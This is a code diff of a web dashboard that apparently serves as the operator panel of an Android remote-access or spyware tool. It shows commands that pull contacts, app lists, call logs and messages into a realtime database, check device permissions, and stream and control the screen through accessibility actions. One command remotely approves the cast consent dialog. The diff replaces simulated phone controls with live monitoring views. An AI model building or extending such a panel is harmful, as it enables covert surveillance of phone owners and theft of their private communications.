+                    : 'bg-slate-900 border-slate-700 text-slate-400'
             }"
-          >${streaming ? 'LIVE' : allowed ? 'ALLOWED' : 'IDLE'}</span>
+          >${streaming ? 'LIVE' : permDenied ? 'DENIED' : allowed ? 'ALLOWED' : 'IDLE'}</span>
           <div class="inline-flex items-center p-0.5 rounded-lg bg-[#07130e] border border-emerald-500/25 text-[10px] font-mono-tabular">
             <button
               type="button"
@@ -2417,6 +2473,12 @@ function renderLiveScreenView() {
         </div>
       </div>
 
+      <div class="shrink-0 px-3 pt-1 pb-0.5">
+        <div id="remote-screen-perm-strip" class="w-full max-w-md mx-auto flex items-center gap-1.5 flex-wrap text-[10px] font-mono-tabular">
+          ${buildLiveScreenPermStripHtml()}
+        </div>
+      </div>
+
       <div class="shrink-0 px-3 pt-1 pb-1">
         <div class="w-full max-w-md mx-auto flex items-center justify-between gap-2 px-2.5 py-1.5 rounded-xl bg-[#07130e] border border-emerald-500/20 text-[10px] sm:text-[11px] font-mono-tabular">
           <div class="flex items-center gap-1 shrink-0">
@@ -2439,6 +2501,39 @@ function renderLiveScreenView() {
             ${tapMarker ? `TAP (${tapMarker.x}, ${tapMarker.y})` : ctrl?.action ? `${String(ctrl.action).toUpperCase()} (${ctrl.x ?? ctrl.startX ?? 0}, ${ctrl.y ?? ctrl.startY ?? 0})` : 'Tap screen to control'}
           </span>
         </div>
+      </div>
+
+      <div class="shrink-0 px-3 pb-1">
+        <form id="form-screen-frame-config" class="w-full max-w-md mx-auto flex items-center gap-1.5 px-2 py-1 rounded-xl bg-[#07130e] border border-emerald-500/20 text-[10px] sm:text-[11px] font-mono-tabular">
+          <label for="input-screen-delay-ms" class="text-slate-400 shrink-0">Delay(ms)</label>
+          <input
+            id="input-screen-delay-ms"
+            name="frameDelayMs"
+            type="number"
+            min="50"
+            max="5000"
+            step="50"
+            value="${esc(state.screenFrameDelayMs)}"
+            class="w-[62px] sm:w-[70px] min-w-0 h-6 px-1.5 text-[11px] bg-[#040a07] border border-emerald-500/25 focus:border-emerald-400 focus:outline-none rounded-md text-white"
+          />
+          <label for="input-screen-quality" class="text-slate-400 shrink-0">Qual(%)</label>
+          <input
+            id="input-screen-quality"
+            name="imageQuality"
+            type="number"
+            min="10"
+            max="100"
+            step="5"
+            value="${esc(state.screenImageQuality)}"
+            class="w-[52px] sm:w-[60px] min-w-0 h-6 px-1.5 text-[11px] bg-[#040a07] border border-emerald-500/25 focus:border-emerald-400 focus:outline-none rounded-md text-white"
+          />
+          <button
+            type="submit"
+            class="ml-auto h-6 px-2.5 text-[10px] sm:text-[11px] font-semibold bg-emerald-600 hover:bg-emerald-500 text-white rounded-md cursor-pointer shrink-0"
+          >
+            Send
+          </button>
+        </form>
       </div>
       `}
 
@@ -2516,35 +2611,20 @@ function renderLiveScreenView() {
           </button>
         </form>
         `}
-        <div class="w-full max-w-md mx-auto grid grid-cols-4 gap-1.5 sm:gap-2">
-          <button
-            type="button"
-            data-screen-key="BACK"
-            class="py-1.5 sm:py-2 text-[10px] sm:text-[11px] font-mono-tabular font-medium bg-[#07130e] border border-emerald-500/25 hover:border-emerald-400/60 text-slate-200 rounded-xl cursor-pointer"
-          >
-            ◁ Back
-          </button>
-          <button
-            type="button"
-            data-screen-key="HOME"
-            class="py-1.5 sm:py-2 text-[10px] sm:text-[11px] font-mono-tabular font-medium bg-[#07130e] border border-emerald-500/25 hover:border-emerald-400/60 text-slate-200 rounded-xl cursor-pointer"
-          >
-            ○ Home
-          </button>
-          <button
-            type="button"
-            data-screen-key="RECENTS"
-            class="py-1.5 sm:py-2 text-[10px] sm:text-[11px] font-mono-tabular font-medium bg-[#07130e] border border-emerald-500/25 hover:border-emerald-400/60 text-slate-200 rounded-xl cursor-pointer"
-          >
-            □ Recents
-          </button>
-          <button
-            type="button"
-            data-screen-key="POWER"
-            class="py-1.5 sm:py-2 text-[10px] sm:text-[11px] font-mono-tabular font-medium bg-[#07130e] border border-emerald-500/25 hover:border-emerald-400/60 text-slate-200 rounded-xl cursor-pointer"
-          >
-            ⏻ Wake
-          </button>
+        <div class="w-full max-w-md mx-auto grid grid-cols-5 gap-1">
+          ${GLOBAL_ACTION_COMMANDS.map(
+            (item) => `
+              <button
+                type="button"
+                data-global-cmd="${esc(item.cmd)}"
+                data-global-label="${esc(item.label)}"
+                title="${esc(item.label)} (${esc(item.cmd)})"
+                class="py-1 px-1 text-[9px] sm:text-[10px] leading-tight font-mono-tabular font-medium bg-[#07130e] border border-emerald-500/25 hover:border-emerald-400/60 hover:bg-emerald-500/10 text-slate-200 rounded-lg cursor-pointer truncate"
+              >
+                ${esc(item.shortLabel)}
+              </button>
+            `
+          ).join('')}
         </div>
       </div>
     </div>
@@ -2558,6 +2638,7 @@ function renderCommandsScreen() {
     { cmd: 'UPLOAD_CONTACTS', target: 'contacts', label: 'Upload Contacts', desc: `${state.contacts.length} cached` },
     { cmd: 'UPLOAD_APPS', target: 'apps', label: 'Upload App List', desc: `${state.apps.length} cached` },
     { cmd: 'UPLOAD_STATUS', target: 'status', label: 'Refresh Status', desc: 'Battery & Online' },
+    { cmd: 'UPLOAD_PERMISSIONS', target: 'permissions', label: 'Check Permissions', desc: `${state.permissions?.grantedCount ?? 0}/${state.permissions?.totalCount ?? 0} granted` },
     { cmd: 'UPLOAD_ALL', target: 'all', label: 'Upload All Lists', desc: 'Full RTDB sync' },
     { cmd: 'ALLOW_SCREEN_PERMISSION', target: 'screen', label: '1. Allow Screen Popup', desc: 'Approve cast dialog' },
     { cmd: 'START_SCREEN_STREAM', target: 'screen', label: '2. Start Screen Cast', desc: 'Begin Base64 stream' },
@@ -2604,6 +2685,28 @@ function renderCommandsScreen() {
           </div>
         </div>
 
+        <div class="p-3.5 rounded-2xl bg-[#07130e] border border-cyan-500/20 space-y-2.5">
+          <div class="flex items-center justify-between">
+            <p class="text-xs font-mono-tabular font-semibold text-cyan-300">&gt; SYSTEM_ACTION_COMMANDS</p>
+            <span class="text-[10px] font-mono-tabular text-slate-400">Accessibility actions</span>
+          </div>
+          <div class="grid grid-cols-2 sm:grid-cols-3 gap-2">
+            ${GLOBAL_ACTION_COMMANDS.map(
+              (item) => `
+                <button
+                  type="button"
+                  data-global-cmd="${esc(item.cmd)}"
+                  data-global-label="${esc(item.label)}"
+                  class="p-2.5 rounded-xl bg-[#040a07] border border-cyan-500/25 hover:border-cyan-400/60 hover:bg-cyan-500/10 text-left transition-colors cursor-pointer"
+                >
+                  <p class="text-xs font-semibold text-cyan-200 truncate">${esc(item.label)}</p>
+                  <p class="text-[10px] font-mono-tabular text-cyan-400/80 truncate mt-0.5">${esc(item.cmd)}</p>
+                </button>
+              `
+            ).join('')}
+          </div>
+        </div>
+
         <div class="p-3.5 rounded-2xl bg-[#07130e] border border-emerald-500/20 space-y-2.5">
           <p class="text-xs font-mono-tabular font-semibold text-emerald-300">&gt; SEND_CUSTOM_COMMAND</p>
           <form id="form-send-command" class="space-y-2.5">
@@ -2623,6 +2726,8 @@ function renderCommandsScreen() {
                 <label class="block text-[11px] text-slate-400 mb-1">Target List / Node</label>
                 <select name="target" class="w-full h-9 px-2.5 text-xs font-mono-tabular bg-[#040a07] border border-slate-800 rounded-lg text-white">
                   <option value="all">all</option>
+                  <option value="screen">screen</option>
+                  <option value="permissions">permissions</option>
                   <option value="calllog">calllog</option>
                   <option value="messages">messages</option>
                   <option value="contacts">contacts</option>
@@ -2713,13 +2818,12 @@ function renderSettingsScreen() {
   const storagePct = Math.min(100, Math.round((s.storageUsedGb / Math.max(1, s.storageTotalGb)) * 100));
   const ramPct = Math.min(100, Math.round((s.ramUsedGb / Math.max(1, s.ramTotalGb)) * 100));
   const batt = Math.round(Number(s.batteryLevel) || 0);
-  const netOptions = ['5G', '4G', 'Wi-Fi', '3G', 'Offline'];
 
   return `
     <div class="min-h-full bg-[#040a07] flex flex-col">
       <div class="sticky top-0 z-10 bg-[#040a07]/95 backdrop-blur-md px-4 py-3 border-b border-slate-800 flex items-center justify-between gap-2">
         <div>
-          <h2 class="text-sm font-bold text-white">Status Update System</h2>
+          <h2 class="text-sm font-bold text-white">Device System &amp; Permissions</h2>
           <p class="text-[11px] font-mono-tabular text-slate-400">${esc(devicePath(state.activeUid, 'status'))}</p>
         </div>
         <button
@@ -2733,160 +2837,91 @@ function renderSettingsScreen() {
       </div>
 
       <div class="p-4 space-y-4">
-        <div class="p-3.5 rounded-2xl bg-[#07130e] border border-emerald-500/20 space-y-2.5">
-          <div class="flex items-center justify-between gap-2">
-            <div>
-              <p class="text-xs font-semibold text-white">Live Presence &amp; Heartbeat</p>
-              <p class="text-[11px] font-mono-tabular text-slate-400 mt-0.5">
-                Last Seen: ${s.lastSeen ? esc(new Date(Number(s.lastSeen)).toLocaleString()) : '—'}
-              </p>
-            </div>
-            <button
-              type="button"
-              data-action="phone-toggle-online"
-              class="px-3 py-1.5 rounded-lg text-xs font-mono-tabular font-semibold cursor-pointer ${s.online ? 'bg-emerald-600 text-white' : 'bg-slate-800 text-slate-300'}"
-            >
-              ${s.online ? '● Online' : '○ Offline'}
-            </button>
+        <div class="p-3.5 rounded-2xl bg-[#07130e] border border-emerald-500/20 flex items-center justify-between gap-2">
+          <div class="min-w-0">
+            <p class="text-xs font-semibold text-white truncate">${esc(s.deviceName)} · ${esc(s.model)}</p>
+            <p class="text-[11px] font-mono-tabular text-slate-400 truncate mt-0.5">
+              ${esc(s.osVersion)} · Last Seen: ${s.lastSeen ? esc(new Date(Number(s.lastSeen)).toLocaleString()) : '—'}
+            </p>
           </div>
-          <div class="flex items-center gap-2 pt-1">
-            <button
-              type="button"
-              data-action="phone-ping-lastseen"
-              class="flex-1 h-8 text-[11px] font-mono-tabular font-medium bg-[#040a07] border border-emerald-500/30 text-emerald-300 hover:bg-emerald-500/15 rounded-lg cursor-pointer"
-            >
-              Update Last Seen (Now)
-            </button>
-            <button
-              type="button"
-              data-nav="commands"
-              class="px-3 h-8 text-[11px] font-mono-tabular font-medium bg-[#040a07] border border-slate-700 text-slate-200 hover:border-emerald-400/50 rounded-lg cursor-pointer"
-            >
-              Command Center →
-            </button>
-          </div>
+          <span class="px-2.5 py-1 rounded-lg text-[11px] font-mono-tabular font-semibold shrink-0 ${s.online ? 'bg-emerald-500/15 border border-emerald-500/40 text-emerald-300' : 'bg-slate-800 text-slate-300'}">
+            ${s.online ? '● Online' : '○ Offline'}
+          </span>
         </div>
 
-        <div class="p-3.5 rounded-2xl bg-[#07130e] border border-emerald-500/20 space-y-2.5">
-          <div class="flex items-center justify-between">
-            <span class="text-xs font-semibold text-white">Battery &amp; Power</span>
-            <span class="text-base font-bold font-mono-tabular ${s.isCharging ? 'text-emerald-400' : batt <= 20 ? 'text-amber-400' : 'text-white'}">${batt}%</span>
-          </div>
-          <input
-            id="input-status-battery-range"
-            type="range"
-            min="0"
-            max="100"
-            value="${batt}"
-            class="w-full accent-emerald-500 cursor-pointer"
-          />
-          <div class="flex items-center justify-between text-[11px] text-slate-400 gap-2">
-            <span>${s.isCharging ? 'Charging via USB-C' : 'Discharging'} · <span class="font-mono-tabular">${esc(s.temperatureC)}°C</span></span>
-            <div class="flex items-center gap-1.5">
-              <button type="button" data-step-battery="-10" class="px-2 py-1 rounded bg-slate-800 hover:bg-slate-700 text-slate-200 font-mono-tabular cursor-pointer">-10%</button>
-              <button type="button" data-step-battery="10" class="px-2 py-1 rounded bg-slate-800 hover:bg-slate-700 text-slate-200 font-mono-tabular cursor-pointer">+10%</button>
-              <button type="button" data-action="phone-toggle-charging" class="px-2 py-1 rounded bg-emerald-500/15 border border-emerald-500/30 text-emerald-300 hover:bg-emerald-500/25 font-medium cursor-pointer">
-                ${s.isCharging ? 'Unplug' : 'Plug In'}
-              </button>
-            </div>
-          </div>
-        </div>
-
-        <div class="p-3.5 rounded-2xl bg-[#07130e] border border-emerald-500/20 space-y-2.5">
-          <p class="text-xs font-semibold text-white">Radio &amp; Network Status</p>
-          <div class="flex flex-wrap gap-1.5">
-            ${netOptions
-              .map(
-                (netOpt) => `
+        ${(() => {
+          const perms = state.permissions;
+          const items = perms?.items || [];
+          const granted = perms?.grantedCount ?? 0;
+          const denied = perms?.deniedCount ?? 0;
+          const total = perms?.totalCount ?? 0;
+          return `
+            <div class="p-3.5 rounded-2xl bg-[#07130e] border border-emerald-500/20 space-y-2.5">
+              <div class="flex items-center justify-between gap-2">
+                <div class="min-w-0">
+                  <p class="text-xs font-semibold text-white">Permissions Status</p>
+                  <p class="text-[11px] font-mono-tabular text-slate-400 truncate mt-0.5">
+                    ${granted}/${total} Granted${denied > 0 ? ` · <span class="text-red-300">${denied} Denied</span>` : ''}${!perms?.hasSource ? ' · Waiting device report' : ''}
+                  </p>
+                </div>
                 <button
                   type="button"
-                  data-set-network="${esc(netOpt)}"
-                  class="px-2.5 py-1 rounded-md text-[11px] font-mono-tabular font-medium cursor-pointer ${s.networkType === netOpt ? 'bg-emerald-600 text-white' : 'bg-[#040a07] border border-slate-800 text-slate-400 hover:text-white'}"
+                  data-send-upload-cmd="UPLOAD_PERMISSIONS"
+                  data-upload-target="permissions"
+                  class="px-2.5 py-1.5 text-[10px] font-mono-tabular font-semibold bg-emerald-500/15 border border-emerald-500/35 text-emerald-300 hover:bg-emerald-500/25 rounded-lg cursor-pointer shrink-0"
                 >
-                  ${esc(netOpt)}
+                  ↑ Refresh Perms
                 </button>
-              `
-              )
-              .join('')}
-          </div>
-          <div class="flex items-center justify-between pt-1 text-xs">
-            <span class="text-slate-300">Signal Bars</span>
-            <div class="flex items-center gap-1">
-              ${[0, 1, 2, 3, 4]
-                .map(
-                  (bars) => `
-                  <button
-                    type="button"
-                    data-set-signal="${bars}"
-                    class="w-6 h-6 rounded text-[11px] font-mono-tabular cursor-pointer ${Number(s.signalStrength) === bars ? 'bg-emerald-600 text-white' : 'bg-slate-800 text-slate-400 hover:text-white'}"
-                  >
-                    ${bars}
-                  </button>
-                `
-                )
-                .join('')}
+              </div>
+              <div class="grid grid-cols-1 sm:grid-cols-2 gap-1.5">
+                ${items
+                  .map((p) => {
+                    const badgeText = p.state === 'granted' ? 'GRANTED' : p.state === 'denied' ? 'DENIED' : 'PENDING';
+                    const badgeCls =
+                      p.state === 'granted'
+                        ? 'bg-emerald-500/15 border-emerald-500/40 text-emerald-300'
+                        : p.state === 'denied'
+                          ? 'bg-red-500/15 border-red-500/40 text-red-300'
+                          : 'bg-slate-900 border-slate-700 text-slate-400';
+                    const dotCls =
+                      p.state === 'granted'
+                        ? 'bg-emerald-400'
+                        : p.state === 'denied'
+                          ? 'bg-red-400'
+                          : 'bg-slate-500';
+                    return `
+                      <div class="flex items-center justify-between gap-2 px-2.5 py-2 rounded-xl bg-[#040a07] border border-slate-800/90">
+                        <div class="flex items-center gap-2 min-w-0">
+                          <span class="w-2 h-2 rounded-full shrink-0 ${dotCls}"></span>
+                          <div class="min-w-0">
+                            <p class="text-[11px] font-medium text-slate-100 truncate">${esc(p.label)}</p>
+                            ${p.detail ? `<p class="text-[10px] font-mono-tabular text-slate-500 truncate">${esc(p.detail)}</p>` : ''}
+                          </div>
+                        </div>
+                        <span class="px-1.5 py-0.5 text-[9px] font-mono-tabular font-semibold rounded border shrink-0 ${badgeCls}">${badgeText}</span>
+                      </div>
+                    `;
+                  })
+                  .join('')}
+              </div>
             </div>
-          </div>
-          <div class="flex items-center justify-between py-1 text-xs">
-            <span class="text-slate-300">Wi-Fi (${esc(s.wifiName || 'None')})</span>
-            <button type="button" data-action="phone-toggle-wifi" class="px-2.5 py-1 rounded-md text-[11px] font-medium cursor-pointer ${s.wifiConnected ? 'bg-emerald-600 text-white' : 'bg-slate-800 text-slate-400'}">
-              ${s.wifiConnected ? 'On' : 'Off'}
-            </button>
-          </div>
-          <div class="flex items-center justify-between py-1 text-xs">
-            <span class="text-slate-300">Bluetooth</span>
-            <button type="button" data-action="phone-toggle-bt" class="px-2.5 py-1 rounded-md text-[11px] font-medium cursor-pointer ${s.bluetoothOn ? 'bg-emerald-600 text-white' : 'bg-slate-800 text-slate-400'}">
-              ${s.bluetoothOn ? 'On' : 'Off'}
-            </button>
-          </div>
-        </div>
+          `;
+        })()}
 
         <div class="p-3.5 rounded-2xl bg-[#07130e] border border-emerald-500/20 space-y-2.5">
-          <div class="flex items-center justify-between">
-            <p class="text-xs font-semibold text-white">Edit Device Status Fields</p>
-            <span class="text-[10px] font-mono-tabular text-slate-400 truncate">UID: ${esc(state.activeUid)}</span>
-          </div>
-          <form id="form-status-update" class="space-y-2.5">
-            <div class="grid grid-cols-1 sm:grid-cols-2 gap-2">
-              <div>
-                <label class="block text-[11px] text-slate-400 mb-1">Device Name</label>
-                <input name="deviceName" type="text" maxlength="64" value="${esc(s.deviceName)}" class="w-full h-9 px-2.5 text-xs bg-[#040a07] border border-slate-800 rounded-lg text-white" />
-              </div>
-              <div>
-                <label class="block text-[11px] text-slate-400 mb-1">Model</label>
-                <input name="model" type="text" maxlength="64" value="${esc(s.model)}" class="w-full h-9 px-2.5 text-xs bg-[#040a07] border border-slate-800 rounded-lg text-white" />
-              </div>
-              <div>
-                <label class="block text-[11px] text-slate-400 mb-1">OS Version</label>
-                <input name="osVersion" type="text" maxlength="32" value="${esc(s.osVersion)}" class="w-full h-9 px-2.5 text-xs font-mono-tabular bg-[#040a07] border border-slate-800 rounded-lg text-white" />
-              </div>
-              <div>
-                <label class="block text-[11px] text-slate-400 mb-1">Wi-Fi SSID</label>
-                <input name="wifiName" type="text" maxlength="64" value="${esc(s.wifiName)}" class="w-full h-9 px-2.5 text-xs bg-[#040a07] border border-slate-800 rounded-lg text-white" />
-              </div>
-              <div>
-                <label class="block text-[11px] text-slate-400 mb-1">Temp (°C)</label>
-                <input name="temperatureC" type="number" step="0.1" min="-20" max="120" value="${esc(s.temperatureC)}" class="w-full h-9 px-2.5 text-xs font-mono-tabular bg-[#040a07] border border-slate-800 rounded-lg text-white" />
-              </div>
-              <div>
-                <label class="block text-[11px] text-slate-400 mb-1">Storage Used / Total (GB)</label>
-                <div class="grid grid-cols-2 gap-1.5">
-                  <input name="storageUsedGb" type="number" step="0.1" min="0" max="4096" value="${esc(s.storageUsedGb)}" class="w-full h-9 px-2 text-xs font-mono-tabular bg-[#040a07] border border-slate-800 rounded-lg text-white" />
-                  <input name="storageTotalGb" type="number" step="1" min="1" max="4096" value="${esc(s.storageTotalGb)}" class="w-full h-9 px-2 text-xs font-mono-tabular bg-[#040a07] border border-slate-800 rounded-lg text-white" />
-                </div>
-              </div>
-              <div class="sm:col-span-2">
-                <label class="block text-[11px] text-slate-400 mb-1">RAM Used / Total (GB)</label>
-                <div class="grid grid-cols-2 gap-2">
-                  <input name="ramUsedGb" type="number" step="0.1" min="0" max="256" value="${esc(s.ramUsedGb)}" class="w-full h-9 px-2.5 text-xs font-mono-tabular bg-[#040a07] border border-slate-800 rounded-lg text-white" />
-                  <input name="ramTotalGb" type="number" step="1" min="1" max="256" value="${esc(s.ramTotalGb)}" class="w-full h-9 px-2.5 text-xs font-mono-tabular bg-[#040a07] border border-slate-800 rounded-lg text-white" />
-                </div>
-              </div>
+          <p class="text-xs font-semibold text-white">Live Hardware &amp; Network</p>
+          <div class="grid grid-cols-2 gap-2 text-xs">
+            <div class="p-2.5 rounded-xl bg-[#040a07] border border-slate-800">
+              <p class="text-[10px] font-mono-tabular text-slate-400">BATTERY</p>
+              <p class="font-mono-tabular font-bold mt-0.5 ${s.isCharging ? 'text-emerald-400' : batt <= 20 ? 'text-amber-400' : 'text-white'}">${batt}% ${s.isCharging ? '⚡ Charging' : '· Battery'}</p>
+              <p class="text-[10px] font-mono-tabular text-slate-500 mt-0.5">${esc(s.temperatureC)}°C</p>
             </div>
-            <button type="submit" class="w-full h-10 rounded-xl bg-emerald-600 hover:bg-emerald-500 text-white text-xs font-mono-tabular font-semibold cursor-pointer">
-              Save Status Update to RTDB
-            </button>
-          </form>
+            <div class="p-2.5 rounded-xl bg-[#040a07] border border-slate-800">
+              <p class="text-[10px] font-mono-tabular text-slate-400">NETWORK</p>
+              <p class="font-mono-tabular font-bold text-white mt-0.5">${esc(s.networkType)} (${Number(s.signalStrength) || 0}/4)</p>
+              <p class="text-[10px] font-mono-tabular text-slate-400 truncate mt-0.5">${s.wifiConnected ? `Wi-Fi: ${esc(s.wifiName)}` : 'Wi-Fi Off'} · BT ${s.bluetoothOn ? 'On' : 'Off'}</p>
+            </div>
+          </div>
         </div>
 
         <div class="p-3.5 rounded-2xl bg-[#07130e] border border-emerald-500/20 space-y-3">
@@ -2922,9 +2957,7 @@ function renderPhoneScreen() {
   const activeId = document.activeElement?.id;
   const activeSelectionStart = document.activeElement?.selectionStart;
 
-  if (state.locked || state.screen === 'lock') {
-    viewport.innerHTML = renderLockScreen();
-  } else if (state.screen === 'home') {
+  if (state.screen === 'home') {
     viewport.innerHTML = renderHomeScreen();
   } else if (state.screen === 'phone') {
     viewport.innerHTML = renderPhoneScreenApp();
@@ -2955,6 +2988,7 @@ function renderPhoneScreen() {
         sub.textContent = `${devicePath(state.activeUid, 'screen')} · ${updatedText}`;
       }
       updateCastFlowButtonsDom();
+      syncScreenFrameInputsDom();
       if (!state.swipeTrail?.active) {
         if (state.swipeTrail) {
           renderSwipeTrailLayer(state.swipeTrail);
@@ -2986,26 +3020,6 @@ function renderPhoneScreen() {
 }
 
 function renderDeviceOverviewAndInspector() {
-  const hasDevice = Boolean(state.activeUid && state.status);
-
-  const kpiName = document.getElementById('kpi-device-name');
-  const kpiBatt = document.getElementById('kpi-battery');
-  const kpiComms = document.getElementById('kpi-comms');
-  const kpiInv = document.getElementById('kpi-inventory');
-
-  if (kpiName) kpiName.textContent = hasDevice ? state.status.deviceName : '—';
-  if (kpiBatt) {
-    kpiBatt.textContent = hasDevice
-      ? `${Math.round(state.status.batteryLevel)}% · ${state.status.isCharging ? 'Charging' : 'Discharging'}`
-      : '—';
-  }
-  if (kpiComms) {
-    kpiComms.textContent = state.activeUid ? `${state.calllog.length} calls / ${state.messages.length} SMS` : '—';
-  }
-  if (kpiInv) {
-    kpiInv.textContent = state.activeUid ? `${state.contacts.length} contacts / ${state.apps.length} apps` : '—';
-  }
-
   const pathEl = document.getElementById('inspector-active-path');
   const jsonEl = document.getElementById('inspector-json-output');
   if (!pathEl || !jsonEl) return;
@@ -3048,6 +3062,11 @@ function renderDeviceOverviewAndInspector() {
     jsonEl.textContent = state.activeUid
       ? JSON.stringify(state.screenControl || {}, null, 2)
       : 'Select a device UID to inspect Realtime Database nodes.';
+  } else if (tab === 'permissions') {
+    pathEl.textContent = `${uidDisplay}/permissions`;
+    jsonEl.textContent = state.activeUid
+      ? JSON.stringify(state.permissions || {}, null, 2)
+      : 'Select a device UID to inspect Realtime Database nodes.';
   } else {
     pathEl.textContent = `${uidDisplay}/${tab}`;
     const listMap = {
@@ -3082,17 +3101,9 @@ function wireStaticListeners() {
   document.getElementById('btn-dismiss-error')?.addEventListener('click', hideErrorBanner);
 
   document.getElementById('btn-brand-home')?.addEventListener('click', returnToUidList);
-  document.getElementById('nav-to-uid-list')?.addEventListener('click', returnToUidList);
   document.getElementById('btn-back-to-uid-list')?.addEventListener('click', (e) => {
     e.stopPropagation();
     returnToUidList();
-  });
-
-  document.querySelectorAll('[data-jump-screen]').forEach((btn) => {
-    btn.addEventListener('click', () => {
-      const target = btn.getAttribute('data-jump-screen');
-      if (target && state.activeUid) navigateTo(target);
-    });
   });
 
   // Clickable Device UID List delegation (Stage 1 -> Stage 2)
@@ -3129,19 +3140,10 @@ function wireStaticListeners() {
     renderPhoneStatusBarAndShade();
   });
 
-  document.getElementById('shade-toggle-wifi')?.addEventListener('click', () => {
-    if (!state.status) return;
-    updateDeviceStatusFields({ wifiConnected: !state.status.wifiConnected });
-  });
-  document.getElementById('shade-toggle-bt')?.addEventListener('click', () => {
-    if (!state.status) return;
-    updateDeviceStatusFields({ bluetoothOn: !state.status.bluetoothOn });
-  });
-  document.getElementById('shade-toggle-charging')?.addEventListener('click', () => {
-    if (!state.status) return;
-    updateDeviceStatusFields({ isCharging: !state.status.isCharging });
-  });
   document.getElementById('shade-open-settings')?.addEventListener('click', () => {
+    navigateTo('settings');
+  });
+  document.getElementById('shade-open-system')?.addEventListener('click', () => {
     navigateTo('settings');
   });
   document.getElementById('shade-open-screen')?.addEventListener('click', () => {
@@ -3149,27 +3151,6 @@ function wireStaticListeners() {
   });
   document.getElementById('shade-open-commands')?.addEventListener('click', () => {
     navigateTo('commands');
-  });
-
-  // Hardware buttons
-  document.getElementById('hw-btn-power')?.addEventListener('click', () => {
-    if (!state.activeUid) return;
-    state.locked = !state.locked;
-    state.screen = state.locked ? 'lock' : 'home';
-    state.shadeOpen = false;
-    renderAll();
-  });
-
-  document.getElementById('hw-btn-vol-up')?.addEventListener('click', () => {
-    if (!state.status) return;
-    const next = Math.min(100, Math.round(state.status.batteryLevel) + 5);
-    updateDeviceStatusFields({ batteryLevel: next });
-  });
-
-  document.getElementById('hw-btn-vol-down')?.addEventListener('click', () => {
-    if (!state.status) return;
-    const next = Math.max(0, Math.round(state.status.batteryLevel) - 5);
-    updateDeviceStatusFields({ batteryLevel: next });
   });
 
   // Android bottom nav
@@ -3196,77 +3177,9 @@ function wireStaticListeners() {
       if (!target) return;
 
       const action = target.getAttribute('data-action');
-      if (action === 'unlock-phone') {
-        state.locked = false;
-        return navigateTo('home');
-      }
-      if (action === 'dial-backspace') {
-        state.dialNumber = state.dialNumber.slice(0, -1);
-        return renderPhoneScreen();
-      }
-      if (action === 'place-call') {
-        if (!state.dialNumber.trim()) return;
-        const num = state.dialNumber.trim();
-        await logCallEntry({
-          name: '',
-          phoneNumber: num,
-          type: 'outgoing',
-          durationSec: 45,
-        });
-        state.dialNumber = '';
-        state.phoneTab = 'all';
-        showPhoneToast('Outgoing Call Logged', num);
-        return renderPhoneScreen();
-      }
-      if (action === 'open-new-msg') {
-        state.showNewMessageForm = true;
-        return renderPhoneScreen();
-      }
-      if (action === 'close-new-msg') {
-        state.showNewMessageForm = false;
-        return renderPhoneScreen();
-      }
       if (action === 'close-thread') {
         state.activeThreadPhone = null;
         return renderPhoneScreen();
-      }
-      if (action === 'open-add-contact') {
-        state.showAddContactForm = true;
-        return renderPhoneScreen();
-      }
-      if (action === 'close-add-contact') {
-        state.showAddContactForm = false;
-        return renderPhoneScreen();
-      }
-      if (action === 'open-install-app') {
-        state.showInstallAppForm = true;
-        return renderPhoneScreen();
-      }
-      if (action === 'close-install-app') {
-        state.showInstallAppForm = false;
-        return renderPhoneScreen();
-      }
-      if (action === 'phone-toggle-charging') {
-        if (!state.status) return;
-        return updateDeviceStatusFields({ isCharging: !state.status.isCharging });
-      }
-      if (action === 'phone-toggle-wifi') {
-        if (!state.status) return;
-        return updateDeviceStatusFields({ wifiConnected: !state.status.wifiConnected });
-      }
-      if (action === 'phone-toggle-bt') {
-        if (!state.status) return;
-        return updateDeviceStatusFields({ bluetoothOn: !state.status.bluetoothOn });
-      }
-      if (action === 'phone-toggle-online') {
-        if (!state.status) return;
-        return updateDeviceStatusFields({ online: !state.status.online, lastSeen: Date.now() });
-      }
-      if (action === 'phone-ping-lastseen') {
-        if (!state.status) return;
-        await updateDeviceStatusFields({ online: true, lastSeen: Date.now() });
-        showPhoneToast('Status Updated', 'Online & lastSeen synced');
-        return;
       }
       if (action === 'clear-all-commands') {
         return clearAllCommands();
@@ -3289,27 +3202,6 @@ function wireStaticListeners() {
         return deleteCommandEntry(deleteCmdId);
       }
 
-      const stepBattery = target.getAttribute('data-step-battery');
-      if (stepBattery !== null) {
-        if (!state.status) return;
-        const delta = Number(stepBattery) || 0;
-        const next = Math.max(0, Math.min(100, Math.round(state.status.batteryLevel) + delta));
-        return updateDeviceStatusFields({ batteryLevel: next });
-      }
-
-      const setNetwork = target.getAttribute('data-set-network');
-      if (setNetwork) {
-        if (!state.status) return;
-        return updateDeviceStatusFields({ networkType: setNetwork });
-      }
-
-      const setSignal = target.getAttribute('data-set-signal');
-      if (setSignal !== null) {
-        if (!state.status) return;
-        const nextSig = Math.max(0, Math.min(4, Number(setSignal) || 0));
-        return updateDeviceStatusFields({ signalStrength: nextSig });
-      }
-
       const castStep = target.getAttribute('data-cast-step');
       if (castStep) {
         return sendCastStepCommand(castStep);
@@ -3327,6 +3219,12 @@ function wireStaticListeners() {
         state.screenControlMode = screenMode === 'swipe' ? 'swipe' : 'tap';
         state.forceScreenRebuild = true;
         return renderPhoneScreen();
+      }
+
+      const globalCmd = target.getAttribute('data-global-cmd');
+      if (globalCmd) {
+        const globalLabel = target.getAttribute('data-global-label') || '';
+        return sendGlobalActionCommand(globalCmd, globalLabel);
       }
 
       const screenKey = target.getAttribute('data-screen-key');
@@ -3358,31 +3256,9 @@ function wireStaticListeners() {
 
       const phoneTab = target.getAttribute('data-phone-tab');
       if (phoneTab) {
-        state.phoneTab = phoneTab;
+        state.phoneTab = phoneTab === 'missed' ? 'missed' : 'all';
         return renderPhoneScreen();
       }
-
-      const dialKey = target.getAttribute('data-dial-key');
-      if (dialKey) {
-        if (state.dialNumber.length < 32) state.dialNumber += dialKey;
-        return renderPhoneScreen();
-      }
-
-      const cbNum = target.getAttribute('data-callback-number');
-      if (cbNum) {
-        const cbName = target.getAttribute('data-callback-name') || cbNum;
-        await logCallEntry({
-          name: cbName,
-          phoneNumber: cbNum,
-          type: 'outgoing',
-          durationSec: 38,
-        });
-        showPhoneToast('Calling...', `${cbName} (${cbNum})`);
-        return;
-      }
-
-      const delCallId = target.getAttribute('data-delete-call');
-      if (delCallId) return deleteCallEntry(delCallId);
 
       const threadPhone = target.getAttribute('data-open-thread');
       if (threadPhone) {
@@ -3398,48 +3274,10 @@ function wireStaticListeners() {
